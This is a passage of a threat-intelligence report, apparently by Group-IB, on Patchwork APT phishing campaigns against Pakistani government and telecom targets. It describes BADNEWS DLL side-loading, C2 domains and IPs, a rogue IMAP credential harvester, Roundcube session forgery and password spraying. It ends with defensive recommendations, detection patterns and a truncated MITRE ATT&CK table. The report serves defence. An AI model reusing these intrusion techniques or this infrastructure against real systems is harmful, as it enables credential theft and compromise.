+<div class="k2-body2"><p class="k2-body2">We did not recover the email behind the second campaign, but its archive, <code>ZONG.rar</code>, followed the same pattern, with a single LNK file, <code>ZONG.lnk</code>, that staged its files in <code>C:\Windows\Tasks</code> instead of the public folder. The decoy, <code>ZONG.pdf</code>, is a genuine internal incident report about fiber outages on the network of another Pakistani mobile operator, obtained from a compromised mailbox. The report included a network diagram, a timeline of events and a root cause analysis, making it particularly relevant to anyone working on that network.</p>
+<p class="k2-body2">This campaign used a different loader. The scheduled task, <code>MicrosoftEdgeUpdateTask</code>, runs <code>NVIDIA_Share.exe</code>, a legitimate executable signed by NVIDIA, which side-loads a malicious <code>libcef.dll</code> that borrows the export names of the genuine Chromium Embedded Framework library. The DLL carries no payload of its own and instead reads <code>Nvidia.png</code>, an image downloaded alongside it, in which a 64-bit build of BADNEWS is stored after the image data and decoded with XOR and RC4. The command also downloaded the two Visual C++ runtime libraries, as it does in every campaign, but these were 32-bit builds that the 64-bit backdoor never uses, which suggests that the operators reuse the same download template without adapting it to the payload. The backdoor beacons to <code>metaslate[.]org</code>, whose origin server is <code>103.168.66[.]36</code>.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 8. Infection chain of the network incident report lure campaign.</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Infrastructure Analysis</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The campaigns used two types of domains: staging domains and command-and-control (C2) domains. The staging domains host the archive, the decoy and the payload files, and carry names that suggest government, security, energy or academic services, such as <code>paksecure[.]org</code>, <code>pakonline[.]org</code>, <code>paksecurity[.]org</code> and <code>pakdigital[.]org</code>. Several of them served more than one campaign, and in one case the same payload was offered from two staging domains at the same time.</p>
+<p class="k2-body2">The C2 domains carry neutral, business-like names, were registered through Namecheap or Spaceship, in several cases behind a privacy service, and sit behind Cloudflare. Despite these measures, Group-IB researchers identified the underlying origin servers, which are listed below.</p>
+</div>
+</div>
+<div class="article-table article-table--scroll">
+<div class="article-table__scroller">
+<table class="article-table__table">
+<thead>
+<tr>
+<th class="k2-subtitle3" dir="auto">C2 domain</th>
+<th class="k2-subtitle3" dir="auto">Origin server</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td class="k2-body3" dir="auto">secscience[.]org</td>
+<td class="k2-body3" dir="auto">162.216.241[.]163</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">graypark[.]org</td>
+<td class="k2-body3" dir="auto">103.215.74[.]70</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">metaslate[.]org</td>
+<td class="k2-body3" dir="auto">103.168.66[.]36</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">techmomentum[.]org</td>
+<td class="k2-body3" dir="auto">162.252.173[.]88</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">techoption[.]org</td>
+<td class="k2-body3" dir="auto">82.29.132[.]122</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">webmajic[.]org</td>
+<td class="k2-body3" dir="auto">5.252.177[.]229</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">javacare[.]org</td>
+<td class="k2-body3" dir="auto">72.51.57[.]5</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">n3rcgovpk[.]org</td>
+<td class="k2-body3" dir="auto">205.234.170[.]30</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">arrayhouse[.]org</td>
+<td class="k2-body3" dir="auto">193.226.78[.]46</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">asiannetmark[.]org</td>
+<td class="k2-body3" dir="auto">185.233.166[.]207</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">gclsi-powers[.]org</td>
+<td class="k2-body3" dir="auto">205.234.170[.]213</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">futuregreenpower[.]org</td>
+<td class="k2-body3" dir="auto">178.83.121[.]208, 142.202.191[.]210</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">gcl-power[.]org</td>
+<td class="k2-body3" dir="auto">74.119.193[.]15</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">lkcert[.]org</td>
+<td class="k2-body3" dir="auto">213.145.86[.]206</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">wtechnote[.]org</td>
+<td class="k2-body3" dir="auto">103.57.248[.]146</td>
+</tr>
+</tbody>
+</table>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Table 1. C2 domains and associated origin servers identified during the investigation</p>
+<p class="k2-body2">To mask the purpose of this infrastructure, the operators placed cloned copies of legitimate websites on the origin servers. A visitor therefore sees the same legitimate-looking website whether the request goes to the C2 domain through Cloudflare or directly to the IP address of the server. The cloned websites included those for a university, a small software company, a travel company and an industrial equipment supplier. These organizations are not connected to the activity; their public websites were copied without their involvement.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 9. Cloned copies of legitimate websites hosted on Patchwork’s C2 infrastructure.</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The same cloned websites appear on servers beyond those used in the campaigns described above. The website returned by <code>javacare[.]org</code> and <code>n3rcgovpk[.]org</code> is also served by <code>coolight[.]org</code>, and the website returned by <code>techmomentum[.]org</code> is also served by <code>technomod[.]org</code>, <code>webzcraft[.]org</code> and <code>seainfoweb[.]org</code>. Two further domains, <code>conteck[.]org</code> and <code>birdlogo[.]org</code>, are hosted on origin servers that we had already identified. All of these domains follow the registration and hosting pattern of the group’s C2 infrastructure.</p>
+<p class="k2-body2">Through the analysis of shared SSL certificates, we identified additional domains linked to the staging domains used in the campaigns, such as <code>asfpk[.]org</code>, <code>pakfileserver[.]org</code>, <code>boxmoto[.]org</code> and <code>pakpower[.]live</code>.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 10. Domains linked to the staging domains through shared SSL certificates.</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">A shared SSL certificate links <code>pakonline[.]org</code> to <code>baykartach[.]com</code> and to the infrastructure behind <code>qavonix[.]org</code> and <code>gov-pksupport[.]org</code>.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 11. Domains linked to pakonline[.]org.</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2"><code>psca-gop[.]org</code> shares SSL certificates with a group of energy-themed domains, such as <code>pakpower[.]org</code>, <code>pkenergy[.]org</code> and <code>pakistanpower[.]org</code>.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 12. Energy-themed domains linked to psca-gop[.]org.</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2"><code>navalinfo[.]org</code> shares an SSL certificate with a second domain, <code>slweserver[.]org</code>.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 13. navalinfo[.]org and slweserver[.]org.</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Inside the Exposed Workspaces</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Group-IB Threat Intelligence researchers identified two separate open directories on different servers, which we refer to as “Workspace_A” and “Workspace_B” throughout this publication. Workspace_A contained the operators’ offensive toolkit, logs, and tool output documenting their activity, while Workspace_B contained only the password lists prepared for a single attack. All data analyzed from these workspaces was publicly accessible, and no access controls were bypassed to obtain it. Group-IB has notified the relevant parties of the identified campaigns and security weaknesses.</p>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h3 class="competitor-hub-article-section__title k2-title-h3 k2-title-h3">Workspace_A: Offensive Toolkit</h3>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Workspace_A was a publicly accessible open directory that exposed the operators’ working environment. It contained shell and Python scripts, reconnaissance and scan results, saved web pages, captured application responses, server logs, password lists, Android application packages and packet captures. Although the directory contained references to penetration testing, including a compiled Python file named <code>pk_pentest</code>, every system it referenced belonged to organizations in Pakistan, and the activity included credential interception and session forgery.</p>
+</div>
+</div>
+<div class="article-slider">
+<div class="article-slider__swiper swiper">
+<div class="swiper-wrapper">
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 14. Directory listing of Patchwork’s exposed workspace.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 15. Directory listing from Workspace_A showing the compiled Python file pk_pentest.</div>
+</div>
+</div>
+<button aria-label="Previous slide" class="article-slider__nav article-slider__nav--prev" type="button"></button>
+<button aria-label="Next slide" class="article-slider__nav article-slider__nav--next" type="button"></button>
+</div>
+<div class="article-slider__pagination"></div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The contents of Workspace_A provided detailed insights into the operators’ working practices and the organization of their offensive tooling. Reconnaissance output, credential attack scripts, exploits, mail server tooling and mobile application packages were stored alongside one another in a single flat directory. The same tools were copied across multiple folders, and many of the offensive scripts variations of earlier versions, with a single family running from <code>probe2.sh</code> to <code>probe64.sh</code>. The activity also occurred in short, concentrated bursts, with hundreds of files produced in a single day followed by periods of no activity.</p>
+</div>
+</div>
+<div class="article-slider">
+<div class="article-slider__swiper swiper">
+<div class="swiper-wrapper">
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 16. Categories of tooling found in Workspace_A.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 17. Repetition across the offensive scripts in Workspace_A.</div>
+</div>
+</div>
+<button aria-label="Previous slide" class="article-slider__nav article-slider__nav--prev" type="button"></button>
+<button aria-label="Next slide" class="article-slider__nav article-slider__nav--next" type="button"></button>
+</div>
+<div class="article-slider__pagination"></div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">Reconnaissance</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The operators scanned large IP ranges and target IP lists to identify responsive hosts and exposed services, examined internet-facing applications for versions, exposed administrative interfaces and indicators of known vulnerabilities, and searched public pages and client-side JavaScript for API routes, service endpoints and exposed files. A separate group of scripts searched public pages, JavaScript files, API documentation and exposed code repositories for SMS gateway, one-time-password and messaging-service endpoints. The operators also acquired Android application packages of targeted services from third-party application stores and extracted the API hosts and routes embedded in them.</p>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">Credential Attacks</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Credential attacks accounted for a large part of the activity. Common, default and organization-themed passwords were submitted to webmail, SSH, control panel and database interfaces. Single passwords were tested across multiple accounts within the same organization, while credentials and account names recovered from one place were reused on other authentication interfaces.</p>
+<p class="k2-body2">The operators also deployed a rogue IMAP service, <code>fake_imap.py</code>, which listened on ports 143 and 993, accepted any LOGIN or AUTHENTICATE request and printed the submitted credentials, and we observed its greeting on the exposed server itself, which confirms that it was running. A companion script, <code>multi_target_attack.sh</code>, then submitted login requests to a fixed list of Roundcube webmail instances with the <code>_host</code> parameter pointing at this service, in an attempt to have those webmail servers forward credentials to it.</p>
+</div>
+</div>
+<div class="article-slider">
+<div class="article-slider__swiper swiper">
+<div class="swiper-wrapper">
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 18. Excerpt of fake_imap.py, a rogue IMAP service that accepts any login and records the submitted credentials.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 18. Excerpt of fake_imap.py, a rogue IMAP service that accepts any login and records the submitted credentials.</div>
+</div>
+</div>
+<button aria-label="Previous slide" class="article-slider__nav article-slider__nav--prev" type="button"></button>
+<button aria-label="Next slide" class="article-slider__nav article-slider__nav--next" type="button"></button>
+</div>
+<div class="article-slider__pagination"></div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Session Forgery and Exposed Data</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Exposed configuration files and operational logs were harvested for credentials, encryption material and session values. After retrieving a backup copy of a Roundcube configuration file that contained the deployment’s encryption key, the operators wrote <code>session_forgery.py</code> shortly afterwards, used the key to build candidate <code>roundcube_sessauth</code> cookies and submitted them first to that mail interface and then to a fixed list of other Roundcube servers, while the same configuration values were tried against MySQL, IMAP and webmail logins.</p>
+<p class="k2-body2">In a second case, application logs retrieved from a mail server contained Control Web Panel autologin values, which were decoded and built into replay automation within minutes of collection, then tested across panel and webmail ports and as IMAP credentials. We found no evidence that either attempt produced an authenticated session.</p>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Exploitation Attempts</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The operators prepared target-specific exploitation requests against internet-facing web applications, mail systems and network devices. The software targeted included the Roundcube and Zimbra mail platforms, Control Web Panel, GeoServer, WordPress plugins and ASP.NET applications, and webshell uploads were attempted through HTTP PUT, WebDAV and application upload forms using PHP and JSP files. Many of these scripts carried CVE identifiers and version numbers in their names and comments, which are the operators’ own labels and which we did not treat as evidence that a vulnerability was present or exploited. A copy of GodPotato, a publicly available privilege escalation tool, was also present in the workspace, although we found no evidence of its use.</p>
+<p class="k2-body2">Against network devices the operators abused Cisco Smart Instal. Evidence recovered from the workspace confirmed that the operators obtained sensitive configuration data from a network device.</p>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Unauthenticated Data Collection</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Using the API routes extracted from the mobile applications, a script named <code>dump_all.sh</code> requested each route without authentication. The recovered output confirmed that the operators obtained application data and additional technical information from exposed services.</p>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">Attribution to Patchwork</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The link between Workspace_A and Patchwork came from the operators’ own files. Among the files recovered from the open directory was a delivery failure notification for an email the operators had tried to send from a compromised mailbox. The mail server had rejected the message because it exceeded the recipient limit. We identified a copy of the same email, with the same sender, subject and sending date, that had reached its recipients and carried a link to pakonline[.]org. The bounce notification is timestamped 10:33 and the delivered copy 10:39 on the same day, which shows that the delivered email was sent from the same mailbox six minutes after the mail server rejected the message recorded in the workspace. This provides direct evidence linking the operators of Workspace_A to the independently observed phishing activity.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 19. The bounce notification saved in the workspace matches a delivered Patchwork phishing email.</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The infection chain behind that link matches the tradecraft we associate with Patchwork, further strengthening the attribution. The lure is hosted on a lookalike domain, delivered as a RAR archive containing a malicious LNK file, and followed by an obfuscated PowerShell command that installs a side-loaded DLL and keeps it running through a scheduled task disguised as a browser update. The same pattern repeats across the phishing campaigns described above, in which the side-loaded DLL carried BADNEWS, a backdoor associated with Patchwork, and several of the domains involved, including <code>pakonline[.]org</code>, <code>ncciapk[.]org</code>, <code>javacare[.]org</code> and <code>techmomentum[.]org</code>, belong to the same infrastructure cluster. One of the side-loading pairs, a Java launcher loading <code>jli.dll</code>, also repeats a combination that Patchwork has used since at least 2017.</p>
+</div>
+</div>
+<div class="article-slider">
+<div class="article-slider__swiper swiper">
+<div class="swiper-wrapper">
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 20. Redacted excerpts of the bounce notification saved in the workspace (left) and the delivered phishing email (right).</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 20. Redacted excerpts of the bounce notification saved in the workspace (left) and the delivered phishing email (right).</div>
+</div>
+</div>
+<button aria-label="Previous slide" class="article-slider__nav article-slider__nav--prev" type="button"></button>
+<button aria-label="Next slide" class="article-slider__nav article-slider__nav--next" type="button"></button>
+</div>
+<div class="article-slider__pagination"></div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Based on the evidence linking the operators of Workspace_A to the phishing campaign, the delivery of the BADNEWS backdoor, the infrastructure shared with earlier Patchwork campaigns and the group’s long-standing focus on Pakistan, we attribute this activity to Patchwork with HIGH confidence.</p>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Workspace_B: Password Spraying Lists</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Workspace_B was a second open directory, hosted on a separate server, containing only two files. Both were password lists aimed at a single organization in Pakistan.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 21. Directory listing of Workspace_B, which contained two credential files.</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Each file pairs every mailbox with every candidate password, and the smaller list is contained within the larger one, which extends both the number of mailboxes and the number of passwords tried against each of them.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 22. The two spray lists in Workspace_B are drawn to scale.</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">More than four in five of these passwords are variations of the organization’s own name, and roughly two in three are plain lowercase words with no digit or symbol, suggesting a high volume password spraying approach based on predictable guesses, rather than leaked or breached credentials.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 23. Construction of the passwords in the two spray lists.</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Victimology</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The activity described in this blog targeted Pakistan, China and Sri Lanka, with Pakistan being the primary focus. Workspace_A referenced more than a hundred organizations in Pakistan, of which roughly three in five were federal and provincial government bodies, about a quarter were private-sector organizations and the remainder were internet service providers and telecommunications companies.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 24. Organizations referenced in Workspace_A, by sector.</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The depth of this targeting varied considerably. Most organizations appear only a handful of times, in scan output or in target lists, while a small group of internet service providers, hosting companies and mail servers receive sustained attention across many scripts. Confirmed access, however, was limited to the cases described above. A reference in the workspace therefore indicates that an organization was of interest to the operators and does not, on its own, indicate a compromise.</p>
+<p class="k2-body2">The phishing campaigns described earlier followed the same pattern. Most were aimed at recipients in government departments, telecommunications companies and internet service providers in Pakistan. The campaigns used lures that impersonated telecommunications providers, federal and provincial government bodies, law enforcement agencies, a university, a transport operator and a port authority.In several cases the emails were sent from compromised mailboxes of organizations in the same sectors.</p>
+<p class="k2-body2">Outside Pakistan, the linked campaigns identified through shared infrastructure were aimed at China and Sri Lanka. In China, the lures addressed universities and research institutions, the aerospace sector and the energy sector. In Sri Lanka, the lure was written for personnel of the armed forces. The infrastructure also includes a lookalike domain imitating a Turkish defense technology company, although we did not observe a campaign that used it.</p>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Conclusion</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The exposed workspaces offered a rare view of Patchwork at work, providing insights into the group’s operational practices, offensive tooling, and intrusion attempts targeting government, telecommunications and internet service provider systems in Pakistan.,A delivery failure notification recovered from Workspace_A enabled Group-IB researchers to directly link the operators to the group’s phishing activity. Following that link, we documented a series of phishing campaigns,primarily targeting Pakistan, with additional campaigns targeting China and Sri Lanka. Nearly all of which relied on the same infection chain of a malicious LNK file, an obfuscated PowerShell command, a side-loaded DLL and a scheduled task that runs every minute.</p>
+<p class="k2-body2">The investigation revealed extensive reuse of offensive tooling and infrastructure, including hundreds of scripts, with one family of scripts ranging from <code>probe2.sh</code> to <code>probe64.sh</code>, password lists built from the target’s own name, and cover websites reused across campaigns. Despite the repetitive nature of these techniques, the recovered data provided evidence of successful data collection by the operators. The phishing campaigns also demonstrated the group’s ability to leverage compromised mailboxes and genuine internal documents to create credible lures for subsequent attacks. The findings highlight how persistent intrusion attempts, combined with the abuse of trusted communications and the reuse of offensive tooling , can pose a significant risk to targeted organizations.</p>
+<p class="k2-body2">Beyond the observed campaigns, the investigation identified additional infrastructure linked to Patchwork that may have been staged for future operations. These findings underscore the importance of continuous threat intelligence and proactive monitoring to identify emerging threats before they materialize into attacks. Organizations in the targeted sectors, particularly in Pakistan and the wider region, should remain vigilant for continued spearphishing and address the security gaps identified in this research. Group-IB continues to track Patchwork’s infrastructure and activity, and customers can access the indicators and detection rules from this research through the Group-IB Threat Intelligence portal.</p>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Recommendations</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Organizations can reduce their exposure to Patchwork’s activities by implementing the following measures, informed by the tactics and techniques observed across the exposed Workspaces and the phishing campaigns described in this blog.</p>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Strengthen Threat Intelligence and Monitoring</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><ul>
+<li>Conduct continuous threat hunting for the indicators in this blog, including lookalike domains imitating government bodies, telecommunications companies and service providers, and C2 requests to paths of the form <code>/&lt;12 characters&gt;/&lt;12 characters&gt;.php</code>.</li>
+<li>Integrate YARA rules and Endpoint Detection and Response (EDR) detections for BADNEWS and the side-loaded DLLs used to load it.</li>
+<li>Subscribe to threat intelligence feeds to receive up-to-date indicators of compromise (IOCs) and tactics, techniques, and procedures (TTPs) related to Patchwork.</li>
+</ul>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Enhance Email and Phishing Defenses</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><ul>
+<li>Quarantine or hold for review password-protected archives arriving from external senders, and block LNK files inside archives and downloads at the mail and web gateways, as the campaigns we analyzed delivered a small RAR archive, usually password-protected, containing a single LNK file.</li>
+<li>Inspect links at click time rather than only on delivery, since most of the archives were hosted on lookalike domains and linked from the email body instead of being attached.</li>
+<li>Train staff to verify unexpected document requests by phone or another channel, even when they appear to come from a known colleague or partner organization, as several emails were sent from genuine but compromised mailboxes and carried the archive password in the email body.</li>
+<li>Organizations whose mailboxes were used to send these emails should reset the affected credentials, enforce multifactor authentication (MFA) and review mailbox rules and recent logins.</li>
+</ul>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Implement Endpoint and Access Controls</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><ul>
+<li>Monitor for scheduled tasks that imitate browser update services, such as <code>GoogleReport</code>, <code>MicrosoftEdgeUpdateTask</code>, <code>GoogleUpdateTaskMachineBA</code>, <code>GoogleErrorReport</code>, <code>GoogleTaskMachineQ</code> and <code>GoogleUpdateTask</code>, especially when they run every minute from <code>C:\Users\Public</code> or <code>C:\Windows\Tasks</code>.</li>
+<li>Alert on executables and DLLs written to <code>C:\Users\Public</code> and <code>C:\Windows\Tasks</code>, and on legitimate signed programs loading DLLs from those folders, which may indicate DLL side-loading.</li>
+<li>Enable PowerShell script block logging and detect PowerShell started from LNK files, <code>cmd.exe</code> or <code>conhost.exe</code> with obfuscated cmdlet names or wildcard lookups such as <code>where p*s*ll.?x?</code>.</li>
+<li>Monitor for new certificates added to the trusted root store and for changes to system proxy settings, which indicate attempts to intercept network traffic.</li>
+</ul>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Strengthen Network and Infrastructure Security</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><ul>
+<li>Block the domains and IP addresses listed in this blog, and monitor for hosts that query public IP lookup services such as <code>myexternalip[.]com</code>, <code>api.iplocation[.]net</code>, <code>api.ipify[.]org</code> or <code>ip2c[.]org</code> shortly before sending POST requests to recently registered domains.</li>
+<li>Disable Cisco Smart Install with <code>no vstack</code> where it is not required, and restrict TCP port 4786 to authorized management systems.</li>
+<li>Remove configuration backups, logs and environment files from web-accessible locations, and rotate any credentials, keys or session secrets they contained.</li>
+<li>Apply multifactor authentication, rate limiting and account lockout where supported and appropriate on webmail, SSH, control panels and database services, and keep internet-facing mail and web applications patched.</li>
+</ul>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Strengthen Long-Term Strategic Defense</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><ul>
+<li>Use application control to prevent executables from running out of user-writable folders such as <code>C:\Users\Public</code> and <code>C:\Windows\Tasks</code>, and limit PowerShell for users who do not need it.</li>
+<li>Enforce least-privilege access controls to limit the ability of malware to establish persistence and interfere with system trust settings.</li>
+<li>Share relevant findings with national CERTs and sector partners, as the same infrastructure and lures were reused across multiple organizations and countries.</li>
+<li>Proactively monitor newly identified infrastructure linked to Patchwork, including domains and servers that have not yet been observed in active campaigns, to identify potential emerging threats.</li>
+</ul>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">MITRE ATT&amp;CK®</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="article-table article-table--scroll">
+<div class="article-table__scroller">
+<table class="article-table__table">
+<thead>
+<tr>
+<th class="k2-subtitle3" dir="auto">Tactic</th>
+<th class="k2-subtitle3" dir="auto">Tactic ID</th>
+<th class="k2-subtitle3" dir="auto">Technique ID</th>
+<th class="k2-subtitle3" dir="auto">Technique</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td class="k2-body3" dir="auto">Reconnaissance</td>
+<td class="k2-body3" dir="auto">TA0043</td>
+<td class="k2-body3" dir="auto">T1595.001</td>
+<td class="k2-body3" dir="auto">Active Scanning: Scanning IP Blocks</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Reconnaissance</td>
+<td class="k2-body3" dir="auto">TA0043</td>
+<td class="k2-body3" dir="auto">T1595.002</td>
+<td class="k2-body3" dir="auto">Active Scanning: Vulnerability Scanning</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Reconnaissance</td>
+<td class="k2-body3" dir="auto">TA0043</td>
+<td class="k2-body3" dir="auto">T1594</td>
+<td class="k2-body3" dir="auto">Search Victim-Owned Websites</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Resource Development</td>
+<td class="k2-body3" dir="auto">TA0042</td>
+<td class="k2-body3" dir="auto">T1583.001</td>
+<td class="k2-body3" dir="auto">Acquire Infrastructure: Domains</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Resource Development</td>
+<td class="k2-body3" dir="auto">TA0042</td>
+<td class="k2-body3" dir="auto">T1583.003</td>
+<td class="k2-body3" dir="auto">Acquire Infrastructure: Virtual Private Server</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Resource Development</td>
+<td class="k2-body3" dir="auto">TA0042</td>
+<td class="k2-body3" dir="auto">T1586.002</td>
+<td class="k2-body3" dir="auto">Compromise Accounts: Email Accounts</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Resource Development</td>
+<td class="k2-body3" dir="auto">TA0042</td>
+<td class="k2-body3" dir="auto">T1587.001</td>
+<td class="k2-body3" dir="auto">Develop Capabilities: Malware</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Resource Development</td>
+<td class="k2-body3" dir="auto">TA0042</td>
+<td class="k2-body3" dir="auto">T1588.002</td>
+<td class="k2-body3" dir="auto">Obtain Capabilities: Tool</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Resource Development</td>
+<td class="k2-body3" dir="auto">TA0042</td>
+<td class="k2-body3" dir="auto">T1608.001</td>
+<td class="k2-body3" dir="auto">Stage Capabilities: Upload Malware</td>
+</tr>
+<tr>
